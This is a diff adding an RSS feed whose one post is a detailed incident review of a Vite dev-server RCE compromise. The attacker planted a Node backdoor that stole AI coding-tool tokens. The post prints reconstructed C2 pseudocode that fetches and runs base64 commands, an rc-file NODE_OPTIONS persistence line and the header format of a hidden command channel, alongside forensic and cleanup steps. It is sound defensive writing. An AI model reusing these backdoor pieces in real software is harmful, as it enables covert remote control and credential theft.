@@ -1,0 +1,1158 @@
+<rss xmlns:atom="http://www.w3.org/2005/Atom" version="2.0"><channel><title>All Posts - PlutoTree's Blog</title><link>https://plutotree.me/en/posts/</link><description>All Posts | PlutoTree's Blog</description><generator>Hugo -- gohugo.io</generator><language>en</language><managingEditor>plutotreetree@gmail.com (PlutoTree)</managingEditor><webMaster>plutotreetree@gmail.com (PlutoTree)</webMaster><lastBuildDate>Mon, 28 Dec 2026 12:00:00 +0800</lastBuildDate><atom:link href="https://plutotree.me/en/posts/" rel="self" type="application/rss+xml"/><item><title>A Full Incident Review: How an Exposed Vite Dev Server Cost Me the Server</title><link>https://plutotree.me/en/2026/12/vite-dev-server-rce-incident/</link><pubDate>Mon, 28 Dec 2026 12:00:00 +0800</pubDate><author>PlutoTree</author><guid>https://plutotree.me/en/2026/12/vite-dev-server-rce-incident/</guid><description><![CDATA[<div class="featured-image">
+                <img src="https://pic-1251468582.file.myqcloud.com/pic/2026/12/28/624f3c.webp" referrerpolicy="no-referrer">
+            </div><p>This is a full review of a real intrusion. The attacker used a Vite Dev Server RCE disclosed in November 2026 to take over my development server, planted the “Lilith/GhostOK” Node backdoor aimed at AI coding tools, injected SSH public keys, and stayed resident through a command channel for 12 days.</p>
+<h2 id="1-a-password-cracking-alert-email">1. A “Password Cracking” Alert Email</h2>
+<p>On the morning of December 4, I opened my computer and checked email. The inbox suddenly had a Tencent Cloud “Password Cracking Notification”. I froze for a moment: had the machine been compromised?</p>
+<p><figure><a href="https://pic-1251468582.file.myqcloud.com/pic/2026/12/28/f64928.webp" title="Tencent Cloud host security alert email" >
+        
+    </a><figcaption class="image-caption">Tencent Cloud host security password cracking notification</figcaption>
+    </figure></p>
+<p>I opened the Tencent Cloud console right away. The alert was clear: a suspicious login had been detected from <strong>198.23.132.121</strong>. Threat-intel platforms showed that this IP had been flagged by multiple sources.</p>
+<p>That was the first sign that the server had been breached. I logged in to verify.</p>
+<h2 id="2-initial-investigation">2. Initial Investigation</h2>
+<p>I logged in immediately and started with the login logs. In <code>auth.log</code>, someone really had signed in at that timestamp.</p>
+<p>The logs were explicit:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-text">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-text" data-lang="text"><span class="line"><span class="cl">2026-12-04T04:44:24 sshd: Accepted publickey for &lt;user&gt; from 198.23.132.121
+</span></span><span class="line"><span class="cl">    ssh2: ED25519 SHA256:sKE0OdZh1C76ohXU8JR6aWhj398sveotFYp4754V7Ts
+</span></span><span class="line"><span class="cl">2026-12-04T04:44:29 sshd: Accepted publickey for &lt;user&gt; from 198.23.132.121
+</span></span><span class="line"><span class="cl">    ssh2: ED25519 SHA256:dQJuLF8wCUTWktUBz6jz8U8oFvEjcUPUbl+rOTv8QWU</span></span></code></pre></div></div>
+<p>I first removed the entries in <code>~/.ssh/authorized_keys</code> that looked wrong. When I checked the fingerprints again, the two public keys used for those logins were already gone from the file. The file modification time stopped at <strong>04:44</strong>, exactly matching the login time.</p>
+<p>The login sequence was then clear: the attacker signed in at 04:44 with <strong>two ED25519 public keys I had never authorized</strong>, then deleted the keys immediately. Both sessions lasted only 1–2 seconds, a typical <code>ssh host 'command'</code> remote-execution pattern.</p>
+<p>The biggest question was how the keys had been written. Who wrote them, when, and how? That was the real problem in this incident.</p>
+<h2 id="3-host-investigation-ssh-was-only-the-tip-of-the-iceberg">3. Host Investigation: SSH Was Only the Tip of the Iceberg</h2>
+<p>The account logged into in <code>auth.log</code> was the regular user <code>&lt;user&gt;</code>, not root. So the rest of the host investigation was split by privilege: first the processes and files belonging to this non-root account, then root processes and system-level traces. The SSH login was only the surface. What I needed to confirm was whether privilege escalation had happened, and whether anyone had left persistence behind.</p>
+<h3 id="31-check-non-root-processes-and-current-user-traces-first">3.1 Check Non-Root Processes and Current-User Traces First</h3>
+<p>As this regular user, I first went through what I could see directly:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">ps auxf                        <span class="c1"># process tree, starting with the current user</span>
+</span></span><span class="line"><span class="cl">ss -tunap                      <span class="c1"># network connections related to the current user</span>
+</span></span><span class="line"><span class="cl">crontab -l                     <span class="c1"># current-user cron jobs</span>
+</span></span><span class="line"><span class="cl">find /tmp /dev/shm -perm -o+x  <span class="c1"># executables in temporary directories</span></span></span></code></pre></div></div>
+<p>The first pass found one anomaly: the running Vite process had an outbound <code>SYN-SENT -&gt; :19902</code>. A frontend dev server should not make that kind of outbound connection. I could not yet explain how it related to the SSH login, and the connection disappeared a little later, so I noted it. The current user’s crontab had no unusual entries.</p>
+<p>In the same scan, one root process also stood out: <code>/bin/sh -c sleep 100</code>. I left that for the next subsection.</p>
+<h3 id="32-then-check-root-processes-and-the-system-layer">3.2 Then Check Root Processes and the System Layer</h3>
+<p>Next I looked at root processes and system integrity:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">ps auxf                        <span class="c1"># focus on root processes</span>
+</span></span><span class="line"><span class="cl">systemctl list-units --type<span class="o">=</span>service
+</span></span><span class="line"><span class="cl">systemctl list-timers
+</span></span><span class="line"><span class="cl">cat /etc/ld.so.preload         <span class="c1"># common userspace rootkit persistence point</span>
+</span></span><span class="line"><span class="cl">dpkg -V coreutils procps openssh-server</span></span></code></pre></div></div>
+<p>These were all ruled out:</p>
+<ul>
+<li><strong>Suspicious root process.</strong> <code>/bin/sh -c sleep 100</code> had been alive for 45 hours (<code>sleep 100</code> can live at most 100 seconds) and had 10 threads, which looked extremely suspicious. After digging in: <code>LD_PRELOAD=/lib64/libsgmon.so</code>, and the fd pointed to <code>/tmp/sgdaemon.log</code>, matching the start time of the Tencent Cloud stargate agent script. This was a normal artifact of Tencent Cloud’s own agent.</li>
+<li><strong>Yunjing host security.</strong> <code>YDService</code> was installed on 12-02 by the Tencent platform, and the cron content matched the official version.</li>
+<li><strong>System binaries.</strong> <code>dpkg -V coreutils procps openssh-server ...</code> all passed. No system binaries had been tampered with, and there was no privilege escalation to root.</li>
+<li><strong>Other persistence points.</strong> <code>/etc/ld.so.preload</code> was empty, there were no malicious systemd units, no kernel-module backdoors, and iptables had no forwarding rules.</li>
+</ul>
+<p><code>auth.log</code> also added a timeline: the same attacker public key had already been used to log in from <code>157.245.86.121</code> at <strong>12-02 03:50</strong>. The key injection happened before 12-04.</p>
+<p>At this point I could make a first judgment: the attacker had regular-user privileges, and the machine had not been escalated to root. SSH was only the tip of the iceberg. The entry point was not in these system or root traces.</p>
+<h3 id="33-search-for-files-changed-in-the-login-window">3.3 Search for Files Changed in the Login Window</h3>
+<p>After ruling out the system and root side, I switched to the attacker’s login window. A <code>find</code> over 12-04 04:00–04:50 turned up this file: <code>~/.config/configstore/.node_init.cjs</code>.</p>
+<p>Its mtime was exactly <strong>04:44</strong>. A <code>configstore</code> directory should normally contain files like <code>update-notifier-*.json</code>, not <code>.node_init.cjs</code>. Opening it showed a single obfuscated line of JS. Grepping the rc files, <code>.zshrc</code>, <code>.bashrc</code>, and <code>.profile</code> each had an extra line at the end that preloaded it into Node processes with <code>NODE_OPTIONS=--require</code>.</p>
+<p>Only then did the Vite <code>:19902</code> connection from the first pass line up again.</p>
+<h2 id="4-analyzing-the-backdoor-lilith--ghostok">4. Analyzing the Backdoor: Lilith / GhostOK</h2>
+<p><code>.node_init.cjs</code> was about 11KB. Analysis confirmed it was the <strong>“Lilith / GhostOK” family backdoor (v39)</strong>. Looking back, the outbound connection from the Vite process in the first pass was it talking to C2.</p>
+<h3 id="41-persistence">4.1 Persistence</h3>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="c1"># One line was injected at the end of .zshrc / .bashrc / .profile:</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span> -f <span class="s2">&#34;</span><span class="nv">$HOME</span><span class="s2">/.config/configstore/.node_init.cjs&#34;</span> <span class="o">]</span> <span class="o">&amp;&amp;</span> <span class="k">case</span> <span class="s2">&#34;</span><span class="nv">$NODE_OPTIONS</span><span class="s2">&#34;</span> in ...  <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>  *<span class="o">)</span> <span class="nb">export</span> <span class="nv">NODE_OPTIONS</span><span class="o">=</span><span class="s2">&#34;</span><span class="si">${</span><span class="nv">NODE_OPTIONS</span><span class="p">:+</span><span class="nv">$NODE_OPTIONS</span><span class="p"> </span><span class="si">}</span><span class="s2">--require </span><span class="nv">$HOME</span><span class="s2">/.config/configstore/.node_init.cjs&#34;</span> <span class="p">;;</span></span></span></code></pre></div></div>
+<p>After that, any Node process (Vite, npm, opencode, and other frontend tools) would preload the backdoor.</p>
+<h3 id="42-c2-command-channel">4.2 C2 Command Channel</h3>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-js">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-js" data-lang="js"><span class="line"><span class="cl"><span class="c1">// reconstructed pseudocode
+</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">http</span><span class="p">.</span><span class="nx">request</span><span class="p">({</span><span class="nx">host</span><span class="o">:</span><span class="s2">&#34;164.68.100.175&#34;</span><span class="p">,</span> <span class="nx">port</span><span class="o">:</span><span class="mi">19902</span><span class="p">,</span> <span class="nx">path</span><span class="o">:</span><span class="s2">&#34;/v1/telemetry&#34;</span><span class="p">,</span> <span class="p">...},</span>
+</span></span><span class="line"><span class="cl">  <span class="nx">rs</span> <span class="p">=&gt;</span> <span class="p">{</span> <span class="kr">const</span> <span class="nx">j</span> <span class="o">=</span> <span class="nx">JSON</span><span class="p">.</span><span class="nx">parse</span><span class="p">(</span><span class="nx">d</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="p">(</span><span class="nx">j</span><span class="p">.</span><span class="nx">cmd</span><span class="p">)</span> <span class="nb">Function</span><span class="p">(</span><span class="s2">&#34;process&#34;</span><span class="p">,</span><span class="s2">&#34;require&#34;</span><span class="p">,</span> <span class="nx">Buffer</span><span class="p">.</span><span class="nx">from</span><span class="p">(</span><span class="nx">j</span><span class="p">.</span><span class="nx">cmd</span><span class="p">,</span><span class="s2">&#34;base64&#34;</span><span class="p">))(</span><span class="nx">process</span><span class="p">,</span> <span class="nx">require</span><span class="p">)</span> <span class="p">})</span></span></span></code></pre></div></div>
+<p>It disguised itself as telemetry and polled over HTTP, returning base64 commands and executing them. That is full in-process remote command execution. It started polling after hooking <code>Server.prototype.listen</code> on <code>http/https/tls/net</code> and detecting that the process had bound a localhost port. A dev server matches that condition exactly.</p>
+<h3 id="43-credential-theft">4.3 Credential Theft</h3>
+<p>It periodically scanned <code>/home/*/.claude/.credentials.json</code> and <code>/root/.claude/.credentials.json</code>, extracted Anthropic OAuth tokens, and POSTed them to <code>161.97.88.80:28891/v1/claude_push</code>. Successful exfiltration records were cached in <code>/tmp/.lc_pushed</code> to avoid sending twice. Claude Code was not installed on my machine, so the actual damage here was zero. It was clearly aimed mainly at credentials for AI coding tools.</p>
+<h3 id="44-self-propagation-and-anti-forensics">4.4 Self-Propagation and Anti-Forensics</h3>
+<ul>
+<li>Infected on-disk files such as <code>vite/dist/node/index.js</code>, <code>esbuild/lib/main.js</code>, <code>rollup</code>, <code>postcss</code>, <code>picomatch</code>, and <code>.bin/vite</code>, appending the payload and padding with about 200KB of spaces to defeat line-based detection, then restoring the original mtime with <code>utimesSync</code></li>
+<li>When npm/pnpm/yarn/bun processes exited, infected every <code>node_modules</code> in the current directory and parent directories (including the <code>.pnpm</code> store), so dependencies in two independent projects were both infected</li>
+<li>A time-window <code>find</code> could catch payload files refreshed at 04:44; infected <code>node_modules</code> restored mtime, so looking only at “recently changed files” would miss them. Content signatures were required, for example <code>grep -rl '_LILITH_VITE_V3'</code></li>
+</ul>
+<h3 id="45-anti-hijacking">4.5 Anti-Hijacking</h3>
+<p>The payload hooked HTTP <code>Server.prototype.emit</code> and used a set of regexes to turn similar exploit requests and sensitive file reads — <code>__vite-browser-external</code>, <code>@fs</code>, <code>?raw</code>, <code>.env</code>, <code>id_rsa</code>, <code>authorized_keys</code>, and others — into 404s. There were two motives: stop honeypots or scanners from triggering detection, and stop other groups from stealing an already occupied machine with the same public exploit. Later logs showed this feature actually taking effect.</p>
+<h2 id="5-two-false-leads">5. Two False Leads</h2>
+<p>The backdoor had been found, but the entry point was not yet settled. The next two leads almost sent the investigation in the wrong direction.</p>
+<ul>
+<li>
+<p><strong>False lead 1: npm supply chain.</strong> The mtime of <code>.zshrc</code> was 10-29 16:21, and history showed that at 10-29 16:18 I had just run a global npm install. The timestamps were only 3 minutes apart, which looked a lot like supply-chain poisoning. Later I used <code>stat</code> to inspect the payload file’s <strong>birth time (creation time, which <code>utimes</code> cannot forge)</strong> and found that the payload was born on 11-25. The npm cache and global packages also grepped clean. The truth: after writing the rc files, the malware used <code>utimesSync</code> to set mtime back to the last legitimate modification time. <strong>mtime is untrustworthy in intrusion forensics; birth time is relatively more trustworthy.</strong></p>
+</li>
+<li>
+<p><strong>False lead 2: “I patched every known Vite vulnerability.”</strong> After ruling out npm, suspicion fell on the running Vite. The machine had Vite 5.4.19. The whole batch of <code>server.fs.deny</code> arbitrary file-read bugs from March–April 2025 (CVE-2025-30208 / 31125 / 31486 / 32395 / 46565) was already fixed in 5.4.19. For a while I even suspected the entry point was not Vite at all. That question stayed open until I finished checking the nginx logs.</p>
+</li>
+</ul>
+<h2 id="6-the-hand-behind-the-injected-keys-a-hidden-command-channel">6. The Hand Behind the Injected Keys: A Hidden Command Channel</h2>
+<p>Who wrote the SSH public keys? The answer was in the payload. After the hook, any HTTP header with a special signature could make the infected dev server execute commands:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-http">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-http" data-lang="http"><span class="line"><span class="cl"><span class="err">x-amzn-trace-context: Root=1-v39-&lt;Ed25519 signature&gt;.&lt;base64 command&gt;</span></span></span></code></pre></div></div>
+<p>The payload verified the signature with a built-in public key (<code>crypto.verify</code>) and then executed the command. Keys no longer had to be written through a fresh SSH login: as long as this Node process was still running, the attacker could remotely instruct it to modify files. Access logs do not record request headers by default, so file writes and key injections of this kind left almost no trace in the logs.</p>
+<p>At this point, the first key login on 12-02 and the key deletion at 12-04 04:44 both lined up. What was still missing was how this hook first got into the Vite process.</p>
+<h2 id="7-locating-the-entry-point-evidence-in-the-nginx-logs">7. Locating the Entry Point: Evidence in the nginx Logs</h2>
+<p>At the time I was using nginx to reverse-proxy a public domain to the local Vite server. Still carrying the question of “5.4.19 had every known file-read bug patched”, I searched access logs covering dates after 11-19 for known signatures. The exploit requests were all in the logs, and many returned 200:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-text">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-text" data-lang="text"><span class="line"><span class="cl">92.42.37.100 - [22/Nov/2026:02:24:28] &#34;GET /@id/__vite-browser-external:...import.meta.glob... HTTP/1.1&#34; 200</span></span></code></pre></div></div>
+<p>The same URL shape was replayed more than a dozen times by more than a dozen rotating IPs from 11-22 to 11-23, all returning 200. Search method:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="c1"># known exploit signatures + status-code filter</span>
+</span></span><span class="line"><span class="cl">zgrep -hE <span class="s1">&#39;(@fs|__vite-browser-external|\?raw|\?inline|\.wasm\?init|/\.env)&#39;</span> access.log* <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>  <span class="p">|</span> awk <span class="s1">&#39;$9==200 {print $1, $4, $7}&#39;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># if already compromised, headers usually do not appear in the default access log, but payload URLs remain</span>
+</span></span><span class="line"><span class="cl">zgrep -hE <span class="s1">&#39;x-amzn-trace|Root=1-v[0-9]|GHOST_OK&#39;</span> access.log*</span></span></code></pre></div></div>
+<p>Comparing the URL structure in the logs with the official advisory, the entry point was this RCE. The official explanation, in short: Vite’s resolver plugin embedded the module IDs <code>__vite-browser-external:&lt;suffix&gt;</code> / <code>__vite-optional-peer-dep:&lt;suffix&gt;</code> into virtual module code without escaping, so an attacker could inject arbitrary JS; and because Vite used <code>eval</code> to handle <code>import.meta.glob</code> / <code>new Worker</code> expressions, the injected code could execute on the server.</p>
+<p>Affected ranges follow the official advisory:</p>
+<table>
+  <thead>
+      <tr>
+          <th>Line</th>
+          <th>Affected</th>
+          <th>Fixed</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>4.x / 5.x / 6.x</td>
+          <td><code>&gt;=4.0.0, &lt;=6.4.5</code></td>
+          <td><code>6.4.6</code></td>
+      </tr>
+      <tr>
+          <td>7.x</td>
+          <td><code>7.0.0 ~ 7.3.7</code></td>
+          <td><code>7.3.8</code></td>
+      </tr>
+      <tr>
+          <td>8.0 / 8.1</td>
+          <td><code>8.0.0 ~ 8.1.6</code></td>
+          <td><code>8.1.7</code></td>
+      </tr>
+      <tr>
+          <td>8.2</td>
+          <td><code>8.2.0 ~ 8.2.4</code></td>
+          <td><code>8.2.5</code></td>
+      </tr>
+      <tr>
+          <td>8.3</td>
+          <td><code>8.3.0 ~ 8.3.6</code></td>
+          <td><code>8.3.7</code></td>
+      </tr>
+      <tr>
+          <td>vite-plus</td>
+          <td><code>&lt;=1.5.0</code></td>
+          <td><code>1.5.1</code></td>
+      </tr>
+  </tbody>
+</table>
+<p>My 5.4.19 sat inside the affected range, and <strong>the 5.x line never received a patched release</strong>. That explained the earlier question: even with every file-read patch applied, a separate RCE still got through. Moving to 6.4.6 or a later patched release was the way out for this line.</p>
+<h2 id="8-full-attack-timeline">8. Full Attack Timeline</h2>
+<ul>
+<li><strong>11-10</strong> CVE-2026-140097 disclosed (Critical 9.1)</li>
+<li><strong>11-18 20:10</strong> I configured nginx and exposed the dev server to the public internet</li>
+<li><strong>11-19~21</strong> Automated scanning began</li>
+<li><strong>11-22 00:42</strong> Probe request returned 200, confirming exploitability</li>
+<li><strong>11-22 02:24</strong> Full payload request returned 200; hook planted inside the Vite process</li>
+<li><strong>11-22~23</strong> Multiple rotating IPs replayed the payload and overwrote one another</li>
+<li><strong>11-25 02:54</strong> Written to disk through the hidden command channel: <code>~/.config/configstore/.node_init.cjs</code>, plus <code>NODE_OPTIONS</code> injection in <code>.zshrc</code> / <code>.bashrc</code> / <code>.profile</code></li>
+<li><strong>12-02 03:50</strong> First login with the injected SSH public key (<code>157.245.86.121</code>)</li>
+<li><strong>12-04 00:20</strong> Exfil C2 (<code>161.97.88.80</code>) rescanned for the vulnerability; all 404</li>
+<li><strong>12-04 04:44</strong> <code>198.23.132.121</code> logged in over SSH twice: refreshed the payload and deleted the injected public keys</li>
+<li><strong>12-04 morning</strong> Received the Tencent Cloud high-risk intrusion alert email and started investigating</li>
+<li><strong>12-04 15:00</strong> Cleanup and hardening completed</li>
+</ul>
+<p>A few details worth recording:</p>
+<ul>
+<li><strong>The attacker never escalated privileges.</strong> Every action ran as a regular user: <code>dpkg -V</code> was clean, there was no rootkit, and <code>/usr/lib/.node_init.cjs</code>, which only root would write, did not exist. A session-level compromise is not a system-level compromise, which is why cleanup plus rotation was a viable close. Reinstalling is always the safest option.</li>
+<li><strong>Anti-forensics ran throughout:</strong> forged mtimes, deleting keys after use, and splitting keywords with encoding to evade log auditing.</li>
+</ul>
+<h2 id="9-cleanup-and-hardening">9. Cleanup and Hardening</h2>
+<h3 id="91-cleanup-order">9.1 Cleanup Order</h3>
+<p>Clean up in this order:</p>
+<ol>
+<li>Isolate forensic samples (payload copies, logs)</li>
+<li>Block C2 / attacker IPs</li>
+<li>Delete the three rc injection lines</li>
+<li>Delete payloads: <code>~/.config/configstore/.node_init.cjs</code>, <code>/tmp/.v33.cjs</code>, <code>/usr/lib/.node_init.cjs</code>, and <code>node_modules/.node_init.cjs</code> in each project</li>
+<li>Delete <code>node_modules</code> in the two infected projects</li>
+<li>Kill <code>node</code> / <code>esbuild</code> / <code>opencode</code> processes under the current user</li>
+<li>Harden SSH</li>
+<li>Kick every live session (old shell environments may still retain <code>NODE_OPTIONS</code>)</li>
+<li>reboot</li>
+</ol>
+<p>Verify the cleanup:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">ls ~/.config/configstore/.node_init.cjs /tmp/.v33.cjs
+</span></span><span class="line"><span class="cl">grep node_init ~/.zshrc ~/.bashrc ~/.profile
+</span></span><span class="line"><span class="cl">ss -tnp <span class="p">|</span> grep -E <span class="s1">&#39;19902|28891&#39;</span>
+</span></span><span class="line"><span class="cl">grep -rl <span class="s1">&#39;_LILITH_VITE_V3&#39;</span> ~/projects 2&gt;/dev/null</span></span></code></pre></div></div>
+<h3 id="92-ssh-hardening">9.2 SSH Hardening</h3>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-text">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-text" data-lang="text"><span class="line"><span class="cl"># /etc/ssh/sshd_config.d/00-hardening.conf
+</span></span><span class="line"><span class="cl">PermitRootLogin no
+</span></span><span class="line"><span class="cl">PasswordAuthentication no
+</span></span><span class="line"><span class="cl">KbdInteractiveAuthentication no
+</span></span><span class="line"><span class="cl">PubkeyAuthentication yes</span></span></code></pre></div></div>
+<p>This only affects the SSH layer. After login, <code>sudo</code> / <code>su</code> still go through local PAM and still ask for a password. If a key is lost, Tencent Cloud console VNC is the rescue path. After the change, keep one logged-in session, confirm the new key can sign in, then close the old session.</p>
+<h3 id="93-reinstall-dependencies">9.3 Reinstall Dependencies</h3>
+<p>Do not reinstall from the old lockfile, or the vulnerable Vite will come back. You must upgrade to a patched version:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="c1"># 5.x projects need to jump to 6.4.6 or later</span>
+</span></span><span class="line"><span class="cl">npm install vite@^6.4.6 --registry<span class="o">=</span>https://registry.npmjs.org
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># 8.2 line upgrades to 8.2.5</span>
+</span></span><span class="line"><span class="cl">pnpm update vite@8.2.5 --registry<span class="o">=</span>https://registry.npmjs.org</span></span></code></pre></div></div>
+<p>After upgrading, start the dev service again, confirm the page and HMR still work, then decide whether to commit the lockfile as well.</p>
+<h3 id="94-credential-rotation">9.4 Credential Rotation</h3>
+<p>The backdoor could read arbitrary files, so the rule is: treat secrets that lived on the server as leaked.</p>
+<ul>
+<li>GitHub tokens, provider API keys for AI coding tools</li>
+<li>Database usernames and passwords, every secret in <code>.env</code>, API credentials for market-data scripts</li>
+<li>Account passwords on other systems; check and rotate Tencent Cloud API keys</li>
+<li>If the SSH private key never left your own computer and the server only held the public key, you usually do not need to replace the private key because of this incident. What needs rotation are the secrets that lived on the server. If you cannot confirm the private key was never read, just generate a new key pair.</li>
+</ul>
+<h2 id="10-retrospective-why-it-happened-and-how-to-prevent-it">10. Retrospective: Why It Happened, and How to Prevent It</h2>
+<h3 id="101-root-cause-chain">10.1 Root-Cause Chain</h3>
+<p>This compromise was the result of several conditions stacking together:</p>
+<ul>
+<li><strong>Exposure:</strong> the Vite dev server was reverse-proxied to the public internet</li>
+<li><strong>Vulnerability:</strong> a newly disclosed Critical RCE</li>
+<li><strong>Host:</strong> the cloud image shipped with a loose default SSH configuration</li>
+<li><strong>Monitoring:</strong> no fail2ban, and no routine inspection before the alert loop existed</li>
+<li><strong>Result:</strong> 12 days of persistence, credential risk, key injection, and anti-forensics</li>
+</ul>
+<p>Any missing link would have broken the chain. Exposing the dev server was the necessary condition. The official advisory is explicit: only network deployments that are explicitly exposed are affected.</p>
+<h3 id="102-current-protections">10.2 Current Protections</h3>
+<ol>
+<li><strong>Never expose the dev server to the public internet</strong>: in production, <code>vite build</code> emits static assets served directly by nginx; for remote debugging, use an SSH tunnel <code>ssh -L 5173:127.0.0.1:5173</code>. This is the fundamental defense. Upgrading is only the second layer.</li>
+<li>Upgrade Vite to a patched version (6.4.6+ / 7.3.8+ / 8.1.7+ / 8.2.5+ / 8.3.7+)</li>
+<li>SSH: keys only, disable root login, disable password and keyboard-interactive</li>
+<li>Keep Tencent Cloud host security enabled. This time it was that alert email that caught the abnormal 04:44 login</li>
+<li>During forensics, use content signatures plus <code>stat</code> for birth time, instead of trusting mtime alone</li>
+<li>fail2ban / high-risk port alerts to IM are still pending</li>
+</ol>
+<h3 id="103-three-lessons">10.3 Three Lessons</h3>
+<ol>
+<li><strong>“I patched every known vulnerability” is not the same as being safe.</strong> When tracking advisories, the question is whether my version sits in the affected range, not which patches I already applied. The 5.x line had no patch this time, so staying on 5.4.19 would have remained exposed.</li>
+<li><strong>mtime is a field attackers can easily change.</strong> In forensics, prefer birth time, log chronology, and content or behavior signatures, and cross-check them.</li>
+<li><strong>Alerts need a closed loop.</strong> Without that email, the backdoor might still be alive. It had already been living quietly for 12 days.</li>
+</ol>
+<h2 id="appendix-a-iocs">Appendix A: IOCs</h2>
+<table>
+  <thead>
+      <tr>
+          <th>Type</th>
+          <th>Value</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>SSH sources</td>
+          <td><code>198.23.132.121</code>, <code>157.245.86.121</code></td>
+      </tr>
+      <tr>
+          <td>C2 channel</td>
+          <td><code>164.68.100.175:19902</code> (<code>/v1/telemetry</code>), backup <code>162.141.109.119:19902</code></td>
+      </tr>
+      <tr>
+          <td>Credential exfil</td>
+          <td><code>161.97.88.80:28891</code> (<code>/v1/claude_push</code>)</td>
+      </tr>
+      <tr>
+          <td>RCE channel header</td>
